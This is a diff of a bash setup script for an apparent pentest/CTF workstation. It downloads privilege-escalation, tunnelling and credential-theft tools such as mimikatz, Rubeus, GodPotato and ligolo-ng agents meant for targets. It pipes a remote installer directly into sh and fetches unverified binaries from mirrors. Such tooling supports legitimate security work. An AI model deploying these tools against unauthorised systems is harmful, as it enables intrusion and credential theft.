+elif [[ -f /usr/share/wordlists/rockyou.txt ]]; then
+    cp /usr/share/wordlists/rockyou.txt "$USER_HOME/wordlists/rockyou.txt"
+    log_success "rockyou.txt copied"
+elif [[ -f "$SECLISTS_PATH/Passwords/Leaked-Databases/rockyou.txt.tar.gz" ]]; then
+    tar -xzf "$SECLISTS_PATH/Passwords/Leaked-Databases/rockyou.txt.tar.gz" -C "$USER_HOME/wordlists/" \
+        && log_success "rockyou.txt extracted from SecLists" || log_warn "Could not extract rockyou.txt"
+else
+    log_warn "rockyou.txt not found (install the 'wordlists' package or SecLists)"
 fi
+chown "$USERNAME":"$USERNAME" "$USER_HOME/wordlists/rockyou.txt" 2>/dev/null || true
 
-# Download PEAS binaries directly
-log_info "Downloading PEAS tools from GitHub releases..."
-mkdir -p "$USER_HOME/tools/scripts"
+# Download PEAS + target-side binaries
+log_info "Downloading target-side scripts and binaries..."
+SCRIPTS_DIR="$USER_HOME/tools/scripts"
+mkdir -p "$SCRIPTS_DIR"
 
-# linPEAS.sh
-if [[ ! -f "$USER_HOME/tools/scripts/linpeas.sh" ]]; then
-    log_info "Downloading linpeas.sh..."
-    if wget --timeout=30 --tries=3 -q https://github.com/carlospolop/PEASS-ng/releases/latest/download/linpeas.sh -O "$USER_HOME/tools/scripts/linpeas.sh" 2>&1 | tee -a "$LOG_FILE"; then
-        chmod +x "$USER_HOME/tools/scripts/linpeas.sh"
-        chown "$USERNAME":"$USERNAME" "$USER_HOME/tools/scripts/linpeas.sh"
-        log_success "linpeas.sh downloaded"
+fetch_script() {
+    # fetch_script <url> <filename> [executable]
+    local url="$1" out="$SCRIPTS_DIR/$2"
+    if [[ -s "$out" ]]; then
+        log_skip "$2 already present"
+        return 0
+    fi
+    if curl -fsSL --retry 3 --connect-timeout 30 "$url" -o "$out"; then
+        [[ "${3:-}" == "x" ]] && chmod +x "$out"
+        log_success "$2 downloaded"
     else
-        log_warn "Failed to download linpeas.sh"
+        rm -f "$out"
+        log_warn "Failed to download $2"
+    fi
+}
+fetch_script "https://github.com/peass-ng/PEASS-ng/releases/latest/download/linpeas.sh"     linpeas.sh x
+fetch_script "https://github.com/peass-ng/PEASS-ng/releases/latest/download/winPEASx64.exe" winpeas.exe
+fetch_script "https://github.com/DominicBreuker/pspy/releases/latest/download/pspy64"       pspy64 x
+
+# ligolo-ng — proxy for this box + agents to drop on Linux/Windows targets
+LIGOLO_DIR="$USER_HOME/tools/ligolo-ng"
+mkdir -p "$LIGOLO_DIR"
+if [[ -x "$LIGOLO_DIR/proxy" ]]; then
+    log_skip "ligolo-ng already present"
+else
+    log_info "Downloading ligolo-ng (proxy + agents)..."
+    for spec in "proxy_.*_linux_amd64\\.tar\\.gz$|proxy" "agent_.*_linux_amd64\\.tar\\.gz$|agent" "agent_.*_windows_amd64\\.zip$|agent.exe"; do
+        IFS='|' read -r pattern binary <<< "$spec"
+        archive="/tmp/ligolo-$binary.pkg"
+        if gh_release_download "nicocha30/ligolo-ng" "$pattern" "$archive"; then
+            extract_dir=$(mktemp -d)
+            if [[ "$pattern" == *zip* ]]; then unzip -q -o "$archive" -d "$extract_dir"; else tar -xzf "$archive" -C "$extract_dir"; fi
+            found=$(find "$extract_dir" -type f -name "$binary" | head -n1)
+            [[ -n "$found" ]] && install -m 755 "$found" "$LIGOLO_DIR/$binary" || log_warn "ligolo-ng $binary not found in archive"
+            rm -rf "$extract_dir" "$archive"
+        fi
+    done
+    [[ -x "$LIGOLO_DIR/proxy" ]] && ln -sfn "$LIGOLO_DIR/proxy" /usr/local/bin/ligolo-proxy && log_success "ligolo-ng installed (ligolo-proxy; agents in ~/tools/ligolo-ng)"
+fi
+# ligolo's TUN interface setup needs CAP_NET_ADMIN — grant it so the proxy runs without sudo
+[[ -x "$LIGOLO_DIR/proxy" ]] && setcap cap_net_admin+ep "$LIGOLO_DIR/proxy" 2>/dev/null || true
+
+# chisel — Linux binary to upload to targets (the local one comes from go install)
+if [[ ! -s "$SCRIPTS_DIR/chisel" ]]; then
+    if gh_release_download "jpillora/chisel" "linux_amd64\\.gz$" /tmp/chisel_linux.gz; then
+        gunzip -c /tmp/chisel_linux.gz > "$SCRIPTS_DIR/chisel" && chmod +x "$SCRIPTS_DIR/chisel" && log_success "chisel (linux target binary) downloaded"
+        rm -f /tmp/chisel_linux.gz
     fi
 else
-    log_skip "linpeas.sh already present"
+    log_skip "chisel (linux target binary) already present"
 fi
 
-# winPEAS.exe
-if [[ ! -f "$USER_HOME/tools/scripts/winpeas.exe" ]]; then
-    log_info "Downloading winPEASx64.exe..."
-    if wget --timeout=30 --tries=3 -q https://github.com/carlospolop/PEASS-ng/releases/latest/download/winPEASx64.exe -O "$USER_HOME/tools/scripts/winpeas.exe" 2>&1 | tee -a "$LOG_FILE"; then
-        chown "$USERNAME":"$USERNAME" "$USER_HOME/tools/scripts/winpeas.exe"
-        log_success "winpeas.exe downloaded"
-    else
-        log_warn "Failed to download winpeas.exe"
-    fi
-else
-    log_skip "winpeas.exe already present"
-fi
-
-# pspy64 — process monitor without root (essential for Linux privesc)
-if [[ ! -f "$USER_HOME/tools/scripts/pspy64" ]]; then
-    log_info "Downloading pspy64..."
-    if wget --timeout=30 --tries=3 -q https://github.com/DominicBreuker/pspy/releases/latest/download/pspy64 -O "$USER_HOME/tools/scripts/pspy64" 2>&1 | tee -a "$LOG_FILE"; then
-        chmod +x "$USER_HOME/tools/scripts/pspy64"
-        chown "$USERNAME":"$USERNAME" "$USER_HOME/tools/scripts/pspy64"
-        log_success "pspy64 downloaded"
-    else
-        log_warn "Failed to download pspy64"
-    fi
-else
-    log_skip "pspy64 already present"
-fi
-
-# stegseek — fast steghide bruteforcer (CTF staple)
+# stegseek — fast steghide bruteforcer (unmaintained since 2021 but still the best at its job)
 if ! command_exists stegseek; then
     log_info "Downloading stegseek..."
-    STEGSEEK_URL=$(curl -s https://api.github.com/repos/RickdeJager/stegseek/releases/latest 2>/dev/null | grep "browser_download_url.*stegseek.*amd64.deb" | head -n1 | cut -d'"' -f4 || true)
-    if [[ -n "$STEGSEEK_URL" ]]; then
-        if wget --timeout=30 --tries=3 -q "$STEGSEEK_URL" -O /tmp/stegseek.deb 2>&1 | tee -a "$LOG_FILE"; then
-            DEBIAN_FRONTEND=noninteractive dpkg -i /tmp/stegseek.deb 2>&1 | tee -a "$LOG_FILE" || \
-                apt-get install -f -y 2>&1 | tee -a "$LOG_FILE" || true
-            rm -f /tmp/stegseek.deb
-            log_success "stegseek installed"
-        else
-            log_warn "Failed to download stegseek"
-        fi
-    else
-        log_warn "Could not find stegseek release URL (non-critical)"
+    if gh_release_download "RickdeJager/stegseek" "amd64\\.deb$" /tmp/stegseek.deb; then
+        apt-get install "${APT_OPTS[@]}" /tmp/stegseek.deb 2>&1 | tee -a "$LOG_FILE" \
+            && log_success "stegseek installed" || log_warn "stegseek .deb failed to install (dependency mismatch on this distro?)"
+        rm -f /tmp/stegseek.deb
     fi
 else
     log_skip "stegseek already installed"
 fi
 
-# rustscan — ultra-fast port scanner
+# rustscan — distro package first (Phase 3), else the release binary. Since
+# 2.4.x the GitHub release ships zipped archives, not a bare .deb.
 if ! command_exists rustscan; then
     log_info "Downloading rustscan..."
-    RUSTSCAN_URL=$(curl -s https://api.github.com/repos/RustScan/RustScan/releases/latest 2>/dev/null | grep "browser_download_url.*amd64.deb" | head -n1 | cut -d'"' -f4 || true)
-    if [[ -n "$RUSTSCAN_URL" ]]; then
-        if wget --timeout=30 --tries=3 -q "$RUSTSCAN_URL" -O /tmp/rustscan.deb 2>&1 | tee -a "$LOG_FILE"; then
-            DEBIAN_FRONTEND=noninteractive dpkg -i /tmp/rustscan.deb 2>&1 | tee -a "$LOG_FILE" || \
-                apt-get install -f -y 2>&1 | tee -a "$LOG_FILE" || true
-            rm -f /tmp/rustscan.deb
-            log_success "rustscan installed"
+    if gh_release_download "RustScan/RustScan" "x86_64-linux-rustscan.*\\.zip$" /tmp/rustscan.zip; then
+        extract_dir=$(mktemp -d)
+        unzip -q -o /tmp/rustscan.zip -d "$extract_dir"
+        for tarball in "$extract_dir"/*.tar.gz; do [[ -f "$tarball" ]] && tar -xzf "$tarball" -C "$extract_dir"; done
+        found=$(find "$extract_dir" -type f -name rustscan | head -n1)
+        if [[ -n "$found" ]]; then
+            install -m 755 "$found" /usr/local/bin/rustscan && log_success "rustscan installed"
         else
-            log_warn "Failed to download rustscan"
+            log_warn "rustscan binary not found in release archive"
         fi
-    else
-        log_warn "Could not find rustscan release URL (non-critical)"
+        rm -rf "$extract_dir" /tmp/rustscan.zip
     fi
 else
     log_skip "rustscan already installed"
@@ -1361,81 +1459,75 @@ fi
 # feroxbuster — recursive web content discovery
 if ! command_exists feroxbuster; then
     log_info "Downloading feroxbuster..."
-    FEROX_URL=$(curl -s https://api.github.com/repos/epi052/feroxbuster/releases/latest 2>/dev/null | grep "browser_download_url.*x86_64.*linux.*gz\"" | head -n1 | cut -d'"' -f4 || true)
-    if [[ -n "$FEROX_URL" ]]; then
-        if wget --timeout=30 --tries=3 -q "$FEROX_URL" -O /tmp/feroxbuster.tar.gz 2>&1 | tee -a "$LOG_FILE"; then
-            tar -xzf /tmp/feroxbuster.tar.gz -C /usr/local/bin feroxbuster 2>/dev/null || \
-                tar -xzf /tmp/feroxbuster.tar.gz -C /tmp && mv /tmp/feroxbuster /usr/local/bin/ 2>/dev/null || true
-            chmod +x /usr/local/bin/feroxbuster 2>/dev/null || true
-            rm -f /tmp/feroxbuster.tar.gz
-            log_success "feroxbuster installed"
-        else
-            log_warn "Failed to download feroxbuster"
-        fi
-    else
-        log_warn "Could not find feroxbuster release URL (non-critical)"
+    if gh_release_download "epi052/feroxbuster" "x86_64-linux-feroxbuster\\.tar\\.gz$" /tmp/feroxbuster.tar.gz; then
+        tar -xzf /tmp/feroxbuster.tar.gz -C /usr/local/bin feroxbuster \
+            && chmod +x /usr/local/bin/feroxbuster && log_success "feroxbuster installed" \
+            || log_warn "feroxbuster extraction failed"
+        rm -f /tmp/feroxbuster.tar.gz
     fi
 else
     log_skip "feroxbuster already installed"
 fi
 
-# Penelope
-if [[ -f "$USER_HOME/tools/repos/penelope/penelope.py" ]]; then
-    ln -sf "$USER_HOME/tools/repos/penelope/penelope.py" "$USER_HOME/tools/scripts/penelope.py"
-    chmod +x "$USER_HOME/tools/repos/penelope/penelope.py"
-    log_success "penelope.py symlinked"
+# BloodHound CE — bloodhound-cli manages the Docker Compose stack.
+# Not started here (it pulls ~1 GB of images and prints a one-time admin
+# password); run `bh-up` the first time you need it.
+BH_DIR="$USER_HOME/tools/bloodhound"
+mkdir -p "$BH_DIR"
+if [[ -x "$BH_DIR/bloodhound-cli" ]]; then
+    log_skip "bloodhound-cli already present"
+elif curl -fsSL --retry 3 "https://github.com/SpecterOps/bloodhound-cli/releases/latest/download/bloodhound-cli-linux-amd64.tar.gz" -o /tmp/bh-cli.tar.gz; then
+    tar -xzf /tmp/bh-cli.tar.gz -C "$BH_DIR" && chmod +x "$BH_DIR/bloodhound-cli" \
+        && log_success "bloodhound-cli installed (~/tools/bloodhound) — run 'bh-up' to start BloodHound CE" \
+        || log_warn "bloodhound-cli extraction failed"
+    rm -f /tmp/bh-cli.tar.gz
 else
-    log_warn "penelope.py not found"
+    log_warn "Failed to download bloodhound-cli (non-critical)"
 fi
+
+chown -R "$USERNAME":"$USERNAME" "$SCRIPTS_DIR" "$LIGOLO_DIR" "$BH_DIR"
 
 # ============================================
 # PHASE 10.5: BINARY EXPLOITATION SETUP
 # ============================================
 log_section "Phase 10.5: Binary Exploitation Tools"
 
-# pwndbg — GDB enhanced for pwn challenges
-if [[ -d "$USER_HOME/tools/repos/pwndbg" ]]; then
-    log_info "Running pwndbg setup..."
-    cd "$USER_HOME/tools/repos/pwndbg"
-    # setup.sh installs into the gdb that's in PATH
-    if DEBIAN_FRONTEND=noninteractive bash setup.sh --quiet 2>&1 | tee -a "$LOG_FILE"; then
-        log_success "pwndbg installed"
-    else
-        log_warn "pwndbg setup had issues — may need manual install"
-    fi
-    cd /
+# pwndbg — official installer, system-wide. It provides a standalone `pwndbg`
+# command (its own bundled GDB + Python env), so it doesn't fight GEF for
+# ~/.gdbinit: `gdb` = GEF, `pwndbg` = pwndbg.
+# (Older versions ran the git repo's setup.sh as root, which configured root's
+# gdb rather than the user's.)
+if command_exists pwndbg; then
+    log_skip "pwndbg already installed"
 else
-    log_warn "pwndbg repo not cloned — skipping (non-critical)"
-fi
-
-# enum4linux-ng — install Python dependencies so the alias works
-if [[ -d "$USER_HOME/tools/repos/enum4linux-ng" ]]; then
-    log_info "Installing enum4linux-ng Python deps..."
-    pip3 install --break-system-packages \
-        impacket ldap3 pycryptodome 2>&1 | tee -a "$LOG_FILE" || true
-    chmod +x "$USER_HOME/tools/repos/enum4linux-ng/enum4linux-ng.py" 2>/dev/null || true
-    log_success "enum4linux-ng ready"
-fi
-
-# gef — GDB Enhanced Features (alternative/supplement to pwndbg)
-GEF_INIT="$USER_HOME/.gdbinit-gef.py"
-if [[ ! -f "$GEF_INIT" ]]; then
-    log_info "Downloading GEF (GDB Enhanced Features)..."
-    if wget -q https://gef.blah.cat/py -O "$GEF_INIT" 2>&1 | tee -a "$LOG_FILE"; then
-        chown "$USERNAME":"$USERNAME" "$GEF_INIT"
-        # Only add to .gdbinit if pwndbg isn't already configured there
-        if [[ ! -f "$USER_HOME/.gdbinit" ]] || ! grep -q "pwndbg\|gef" "$USER_HOME/.gdbinit" 2>/dev/null; then
-            echo "source $GEF_INIT" >> "$USER_HOME/.gdbinit"
-            chown "$USERNAME":"$USERNAME" "$USER_HOME/.gdbinit"
-            log_success "GEF configured as default GDB plugin"
-        else
-            log_info "GEF downloaded to ~/.gdbinit-gef.py (pwndbg already configured in .gdbinit)"
-        fi
+    log_info "Installing pwndbg (official installer)..."
+    if curl --proto '=https' --tlsv1.2 -LsSf https://install.pwndbg.re | sh -s -- -t pwndbg-gdb 2>&1 | tee -a "$LOG_FILE"; then
+        command_exists pwndbg && log_success "pwndbg installed" || log_warn "pwndbg installer finished but 'pwndbg' is not on PATH"
     else
+        log_warn "pwndbg install failed — see https://pwndbg.re/stable/setup"
+    fi
+fi
+
+# gef — GDB Enhanced Features, the default plugin for plain `gdb`
+GEF_INIT="$USER_HOME/.gdbinit-gef.py"
+if [[ ! -s "$GEF_INIT" ]]; then
+    log_info "Downloading GEF (GDB Enhanced Features)..."
+    if curl -fsSL --retry 3 https://gef.blah.cat/py -o "$GEF_INIT"; then
+        chown "$USERNAME":"$USERNAME" "$GEF_INIT"
+        log_success "GEF downloaded"
+    else
+        rm -f "$GEF_INIT"
         log_warn "Failed to download GEF (non-critical)"
     fi
 else
     log_skip "GEF already downloaded"
+fi
+if [[ -s "$GEF_INIT" ]] && ! grep -q "gdbinit-gef.py" "$USER_HOME/.gdbinit" 2>/dev/null; then
+    # Drop any stale pwndbg line from older git-clone installs so the two don't double-load
+    [[ -f "$USER_HOME/.gdbinit" ]] && sed -i '/pwndbg\/gdbinit.py/d' "$USER_HOME/.gdbinit"
+    echo "source $GEF_INIT" >> "$USER_HOME/.gdbinit"
+    chown "$USERNAME":"$USERNAME" "$USER_HOME/.gdbinit"
+    log_success "GEF configured as default GDB plugin"
 fi
 
 # ============================================
@@ -1443,208 +1535,106 @@ fi
 # ============================================
 log_section "Phase 11: Installing Windows Binaries"
 
-mkdir -p "$USER_HOME/tools/windows"
-cd "$USER_HOME/tools/windows"
+WIN_DIR="$USER_HOME/tools/windows"
+mkdir -p "$WIN_DIR"
+cd "$WIN_DIR"
 
-# SharpHound
-if [[ ! -f "SharpHound.exe" ]]; then
-    log_info "Downloading SharpHound..."
-
-    # Try GitHub API first
-    SHARPHOUND_URL=$(curl -s https://api.github.com/repos/BloodHoundAD/SharpHound/releases/latest 2>/dev/null | grep "browser_download_url.*SharpHound.*zip" | head -n 1 | cut -d '"' -f 4 || true)
-
-    if [[ -z "$SHARPHOUND_URL" ]]; then
-        log_warn "GitHub API failed, trying direct download..."
-        SHARPHOUND_URL="https://github.com/BloodHoundAD/SharpHound/releases/download/v2.5.8/SharpHound-v2.5.8.zip"
+# fetch_win <filename> <url> [fallback url]
+fetch_win() {
+    local name="$1" url
+    shift
+    if [[ -s "$name" ]]; then
+        log_skip "$name already present"
+        return 0
     fi
-
-    log_info "URL: $SHARPHOUND_URL"
-
-    if wget -q "$SHARPHOUND_URL" -O SharpHound.zip 2>&1 | tee -a "$LOG_FILE"; then
-        if [[ -f "SharpHound.zip" ]] && [[ -s "SharpHound.zip" ]]; then
-            unzip -q -o SharpHound.zip 2>/dev/null || log_warn "Unzip had issues"
-            rm -f SharpHound.zip
-
-            if [[ -f "SharpHound.exe" ]]; then
-                log_success "SharpHound.exe downloaded"
-            else
-                log_warn "SharpHound.exe not found after extraction"
-            fi
-        else
-            log_warn "SharpHound.zip download was empty or failed"
-            rm -f SharpHound.zip
+    for url in "$@"; do
+        [[ -z "$url" ]] && continue
+        if curl -fsSL --retry 3 --connect-timeout 30 "$url" -o "$name" && [[ -s "$name" ]]; then
+            log_success "$name downloaded"
+            return 0
         fi
-    else
-        log_warn "Failed to download SharpHound (non-critical)"
+    done
+    rm -f "$name"
+    log_warn "Could not fetch $name (non-critical)"
+    return 0
+}
+
+# GhostPack tools: Flangvik/SharpCollection is rebuilt from upstream source
+# regularly; the r3motecontrol mirror is kept only as a fallback (it's stale).
+SHARPCOLL="https://github.com/Flangvik/SharpCollection/raw/master/NetFramework_4.7_Any"
+GHOSTPACK_OLD="https://github.com/r3motecontrol/Ghostpack-CompiledBinaries/raw/master"
+fetch_win Rubeus.exe     "$SHARPCOLL/Rubeus.exe"     "$GHOSTPACK_OLD/Rubeus.exe"
+fetch_win Seatbelt.exe   "$SHARPCOLL/Seatbelt.exe"   "$GHOSTPACK_OLD/Seatbelt.exe"
+fetch_win SharpDPAPI.exe "$SHARPCOLL/SharpDPAPI.exe" "$GHOSTPACK_OLD/SharpDPAPI.exe"
+
+# SharpHound — the repo moved from BloodHoundAD to SpecterOps. Must be the CE
+# collector (v2.x) to import into BloodHound CE.
+if [[ ! -s SharpHound.exe ]]; then
+    log_info "Downloading SharpHound (CE)..."
+    if gh_release_download "SpecterOps/SharpHound" "SharpHound.*\\.zip$" SharpHound.zip; then
+        unzip -q -o SharpHound.zip -x '*.pdb' 2>/dev/null || log_warn "Unzip had issues"
+        rm -f SharpHound.zip
+        [[ -s SharpHound.exe ]] && log_success "SharpHound.exe downloaded" || log_warn "SharpHound.exe not found after extraction"
     fi
 else
     log_skip "SharpHound.exe already present"
 fi
 
-# Seatbelt
-if [[ ! -f "Seatbelt.exe" ]]; then
-    log_info "Downloading Seatbelt..."
-    if wget -q https://github.com/r3motecontrol/Ghostpack-CompiledBinaries/raw/master/Seatbelt.exe -O Seatbelt.exe 2>&1 | tee -a "$LOG_FILE"; then
-        if [[ -f "Seatbelt.exe" ]] && [[ -s "Seatbelt.exe" ]]; then
-            log_success "Seatbelt.exe downloaded"
-        else
-            log_warn "Seatbelt.exe download was empty"
-            rm -f Seatbelt.exe
-        fi
-    else
-        log_warn "Could not fetch Seatbelt.exe (non-critical)"
-    fi
-else
-    log_skip "Seatbelt.exe already present"
-fi
+# PowerView (archived upstream, still the reference; powerview.py is installed via pipx for use from Linux)
+fetch_win PowerView.ps1 "https://raw.githubusercontent.com/PowerShellMafia/PowerSploit/master/Recon/PowerView.ps1"
 
-# Rubeus
-if [[ ! -f "Rubeus.exe" ]]; then
-    log_info "Downloading Rubeus..."
-    if wget -q https://github.com/r3motecontrol/Ghostpack-CompiledBinaries/raw/master/Rubeus.exe -O Rubeus.exe 2>&1 | tee -a "$LOG_FILE"; then
-        if [[ -f "Rubeus.exe" ]] && [[ -s "Rubeus.exe" ]]; then
-            log_success "Rubeus.exe downloaded"
-        else
-            log_warn "Rubeus.exe download was empty"
-            rm -f Rubeus.exe
-        fi
-    else
-        log_warn "Could not fetch Rubeus.exe (non-critical)"
-    fi
-else
-    log_skip "Rubeus.exe already present"
-fi
+# nc.exe — Netcat for Windows
+fetch_win nc.exe "https://github.com/int0x33/nc.exe/raw/master/nc64.exe"
 
-# PowerView
-if [[ ! -f "PowerView.ps1" ]]; then
-    log_info "Downloading PowerView..."
-    if wget -q https://raw.githubusercontent.com/PowerShellMafia/PowerSploit/master/Recon/PowerView.ps1 -O PowerView.ps1 2>&1 | tee -a "$LOG_FILE"; then
-        if [[ -f "PowerView.ps1" ]] && [[ -s "PowerView.ps1" ]]; then
-            log_success "PowerView.ps1 downloaded"
-        else
-            log_warn "PowerView.ps1 download was empty"
-            rm -f PowerView.ps1
-        fi
-    else
-        log_warn "Could not fetch PowerView.ps1 (non-critical)"
-    fi
-else
-    log_skip "PowerView.ps1 already present"
-fi
-
-# nc.exe — Netcat for Windows (from nmap's bundled binaries)
-if [[ ! -f "nc.exe" ]]; then
-    log_info "Downloading nc.exe (Windows netcat)..."
-    if wget -q https://github.com/int0x33/nc.exe/raw/master/nc64.exe -O nc.exe 2>&1 | tee -a "$LOG_FILE" && [[ -s "nc.exe" ]]; then
-        log_success "nc.exe downloaded"
-    else
-        rm -f nc.exe
-        log_warn "Could not fetch nc.exe (non-critical)"
-    fi
-else
-    log_skip "nc.exe already present"
-fi
-
-# Chisel.exe — TCP/UDP tunnel for Windows targets
-if [[ ! -f "chisel.exe" ]]; then
-    log_info "Downloading Chisel.exe (Windows)..."
-    CHISEL_WIN_URL=$(curl -s https://api.github.com/repos/jpillora/chisel/releases/latest 2>/dev/null | grep "browser_download_url.*windows_amd64" | head -n1 | cut -d'"' -f4 || true)
-    if [[ -n "$CHISEL_WIN_URL" ]]; then
-        if wget -q "$CHISEL_WIN_URL" -O /tmp/chisel_win.gz 2>&1 | tee -a "$LOG_FILE"; then
-            gunzip -c /tmp/chisel_win.gz > chisel.exe 2>/dev/null || true
-            rm -f /tmp/chisel_win.gz
-            [[ -s "chisel.exe" ]] && log_success "chisel.exe downloaded" || { rm -f chisel.exe; log_warn "chisel.exe extraction failed"; }
-        else
-            log_warn "Failed to download chisel.exe"
-        fi
-    else
-        log_warn "Could not find chisel Windows release URL"
+# chisel.exe — TCP/UDP tunnel for Windows targets
+if [[ ! -s chisel.exe ]]; then
+    if gh_release_download "jpillora/chisel" "windows_amd64\\.gz$" /tmp/chisel_win.gz; then
+        gunzip -c /tmp/chisel_win.gz > chisel.exe 2>/dev/null || true
+        rm -f /tmp/chisel_win.gz
+        [[ -s chisel.exe ]] && log_success "chisel.exe downloaded" || { rm -f chisel.exe; log_warn "chisel.exe extraction failed"; }
     fi
 else
     log_skip "chisel.exe already present"
 fi
 
-# Certify.exe — ADCS (Active Directory Certificate Services) exploitation
-# Pulled from our own fork (Jamie-loring/Certify-2.0) rather than the generic Ghostpack build
-if [[ ! -f "Certify.exe" ]]; then
-    log_info "Downloading Certify.exe (Certify-2.0 fork)..."
-    if wget -q https://raw.githubusercontent.com/Jamie-loring/Certify-2.0/main/Certify.exe -O Certify.exe 2>&1 | tee -a "$LOG_FILE" && [[ -s "Certify.exe" ]]; then
-        log_success "Certify.exe downloaded"
-    else
-        rm -f Certify.exe
-        log_warn "Could not fetch Certify.exe (non-critical)"
-    fi
-else
-    log_skip "Certify.exe already present"
-fi
+# ligolo-ng Windows agent (downloaded in Phase 10) — keep a copy with the other Windows tools
+[[ -s "$USER_HOME/tools/ligolo-ng/agent.exe" ]] && cp -n "$USER_HOME/tools/ligolo-ng/agent.exe" ligolo-agent.exe 2>/dev/null || true
 
-# KrbRelayUp.exe — Kerberos relay for Windows privesc (no prebuilt releases; must compile from source)
-# https://github.com/Dec0ne/KrbRelayUp
+# Certify.exe — ADCS exploitation, from our own fork (Jamie-loring/Certify-2.0)
+fetch_win Certify.exe "https://raw.githubusercontent.com/Jamie-loring/Certify-2.0/main/Certify.exe"
+
+# KrbRelayUp.exe — no prebuilt releases; compile from source if needed
 log_skip "KrbRelayUp.exe — no prebuilt releases available, compile from source if needed"
 
-# PrintSpoofer64.exe — Windows printer spooler privesc
-if [[ ! -f "PrintSpoofer64.exe" ]]; then
-    log_info "Downloading PrintSpoofer64.exe..."
-    if wget -q https://github.com/itm4n/PrintSpoofer/releases/latest/download/PrintSpoofer64.exe -O PrintSpoofer64.exe 2>&1 | tee -a "$LOG_FILE" && [[ -s "PrintSpoofer64.exe" ]]; then
-        log_success "PrintSpoofer64.exe downloaded"
-    else
-        rm -f PrintSpoofer64.exe
-        log_warn "Could not fetch PrintSpoofer64.exe (non-critical)"
-    fi
-else
-    log_skip "PrintSpoofer64.exe already present"
-fi
+# Potatoes / token impersonation
+fetch_win PrintSpoofer64.exe "https://github.com/itm4n/PrintSpoofer/releases/latest/download/PrintSpoofer64.exe"
+fetch_win GodPotato-NET4.exe "$(gh_release_asset BeichenDream/GodPotato 'NET4[.]exe$')"
 
-# GodPotato-NET4.exe — Windows token impersonation / potato attack
-if [[ ! -f "GodPotato-NET4.exe" ]]; then
-    log_info "Downloading GodPotato-NET4.exe..."
-    GODPOTATO_URL=$(curl -s https://api.github.com/repos/BeichenDream/GodPotato/releases/latest 2>/dev/null | grep "browser_download_url.*NET4.exe" | head -n1 | cut -d'"' -f4 || true)
-    if [[ -n "$GODPOTATO_URL" ]]; then
-        if wget -q "$GODPOTATO_URL" -O GodPotato-NET4.exe 2>&1 | tee -a "$LOG_FILE" && [[ -s "GodPotato-NET4.exe" ]]; then
-            log_success "GodPotato-NET4.exe downloaded"
-        else
-            rm -f GodPotato-NET4.exe
-            log_warn "GodPotato-NET4.exe download failed"
-        fi
-    else
-        log_warn "Could not find GodPotato release URL (non-critical)"
+# RunasCs — run as another user with known creds (HTB staple for lateral moves)
+if [[ ! -s RunasCs.exe ]]; then
+    if gh_release_download "antonioCoco/RunasCs" "RunasCs\\.zip$" /tmp/RunasCs.zip; then
+        unzip -q -o -j /tmp/RunasCs.zip "*.exe" "*.ps1" -d . 2>/dev/null || true
+        rm -f /tmp/RunasCs.zip
+        [[ -s RunasCs.exe ]] && log_success "RunasCs.exe downloaded" || log_warn "RunasCs.exe extraction failed"
     fi
 else
-    log_skip "GodPotato-NET4.exe already present"
-fi
-
-# SharpDPAPI.exe — DPAPI credential extraction
-if [[ ! -f "SharpDPAPI.exe" ]]; then
-    log_info "Downloading SharpDPAPI.exe..."
-    if wget -q https://github.com/r3motecontrol/Ghostpack-CompiledBinaries/raw/master/SharpDPAPI.exe -O SharpDPAPI.exe 2>&1 | tee -a "$LOG_FILE" && [[ -s "SharpDPAPI.exe" ]]; then
-        log_success "SharpDPAPI.exe downloaded"
-    else
-        rm -f SharpDPAPI.exe
-        log_warn "Could not fetch SharpDPAPI.exe (non-critical)"
-    fi
-else
-    log_skip "SharpDPAPI.exe already present"
+    log_skip "RunasCs.exe already present"
 fi
 
 # mimikatz — credential extraction (pre-compiled)
-if [[ ! -f "mimikatz.exe" ]]; then
+if [[ ! -s mimikatz.exe ]]; then
     log_info "Downloading mimikatz..."
-    MIMI_URL=$(curl -s https://api.github.com/repos/gentilkiwi/mimikatz/releases/latest 2>/dev/null | grep "browser_download_url.*mimikatz_trunk.zip" | head -n1 | cut -d'"' -f4 || true)
-    if [[ -n "$MIMI_URL" ]]; then
-        if wget -q "$MIMI_URL" -O /tmp/mimikatz.zip 2>&1 | tee -a "$LOG_FILE"; then
-            unzip -q -j /tmp/mimikatz.zip "*/x64/mimikatz.exe" -d . 2>/dev/null || \
-                unzip -q /tmp/mimikatz.zip "x64/mimikatz.exe" -d /tmp/mimi_extract && mv /tmp/mimi_extract/x64/mimikatz.exe . 2>/dev/null || true
-            rm -f /tmp/mimikatz.zip
-            [[ -s "mimikatz.exe" ]] && log_success "mimikatz.exe downloaded" || { log_warn "mimikatz.exe extraction failed"; rm -f mimikatz.exe; }
-        else
-            log_warn "Failed to download mimikatz"
-        fi
-    else
-        log_warn "Could not find mimikatz release URL (non-critical)"
+    if gh_release_download "gentilkiwi/mimikatz" "mimikatz_trunk\\.zip$" /tmp/mimikatz.zip; then
+        unzip -q -o -j /tmp/mimikatz.zip "x64/mimikatz.exe" -d . 2>/dev/null || true
+        rm -f /tmp/mimikatz.zip
+        [[ -s mimikatz.exe ]] && log_success "mimikatz.exe downloaded" || { log_warn "mimikatz.exe extraction failed"; rm -f mimikatz.exe; }
     fi
 else
     log_skip "mimikatz.exe already present"
 fi
+
+chown -R "$USERNAME":"$USERNAME" "$WIN_DIR"
+cd /
 
 # ============================================
 # PHASE 12: CUSTOM ENVIRONMENT FILE
@@ -1665,40 +1655,62 @@ export PATH=$GOROOT/bin:$GOPATH/bin:$PATH
 # ============================================
 # IMPACKET SHORTCUTS (no more "impacket-" prefix!)
 # ============================================
-alias secretsdump='impacket-secretsdump'
-alias GetNPUsers='impacket-GetNPUsers'
-alias GetUserSPNs='impacket-GetUserSPNs'
-alias smbclient='impacket-smbclient'
-alias smbserver='impacket-smbserver'
-alias psexec='impacket-psexec'
-alias wmiexec='impacket-wmiexec'
-alias dcomexec='impacket-dcomexec'
-alias atexec='impacket-atexec'
-alias smbexec='impacket-smbexec'
-alias GetADUsers='impacket-GetADUsers'
-alias GetADComputers='impacket-GetADComputers'
-alias getTGT='impacket-getTGT'
-alias getST='impacket-getST'
-alias ticketer='impacket-ticketer'
-alias lookupsid='impacket-lookupsid'
-alias reg='impacket-reg'
-alias rpcdump='impacket-rpcdump'
-alias samrdump='impacket-samrdump'
+# Works with either the distro's impacket-scripts (impacket-secretsdump) or the
+# pipx install (secretsdump.py). Samba's real `smbclient` is NOT shadowed —
+# use `impacket-smbclient`/`smbclient.py` for the impacket one.
+for _imp in secretsdump GetNPUsers GetUserSPNs smbserver psexec wmiexec dcomexec \
